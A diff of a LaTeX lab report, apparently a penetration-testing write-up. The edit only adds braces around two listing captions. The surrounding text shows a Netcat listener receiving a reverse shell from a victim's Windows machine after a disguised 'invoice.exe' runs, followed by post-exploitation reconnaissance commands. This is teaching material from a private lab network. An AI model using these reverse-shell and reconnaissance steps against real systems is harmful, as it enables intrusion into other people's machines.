@@ -154,14 +154,14 @@ It is worth noting that Microsoft Edge displayed a security warning during the d
 % ─────────────────────────────────────────────
 \subsection{Establishing the Reverse Shell}
 The moment \texttt{invoice.exe} ran on the victim, the Netcat listener on the attacker machine produced the following output:
-\begin{lstlisting}[caption=Reverse shell session received on attacker machine]
+\begin{lstlisting}[caption={Reverse shell session received on attacker machine}]
 connect to [192.168.29.114] from [192.168.29.116] 52019
 Microsoft Windows [Version 10.0.19045.4894]
 (c) Microsoft Corporation. All rights reserved.
 C:\Users\victim\Downloads>
 \end{lstlisting}
 This confirmed a live, interactive Windows command shell running within the context of the victim's user session. The attacker was now operating as that user, with full access to anything that user could access. Initial reconnaissance commands were run to understand the scope of access:
-\begin{lstlisting}[language=bash, caption=Post-exploitation reconnaissance commands]
+\begin{lstlisting}[language=bash, caption={Post-exploitation reconnaissance commands}]
 whoami
 hostname
 ipconfig /all
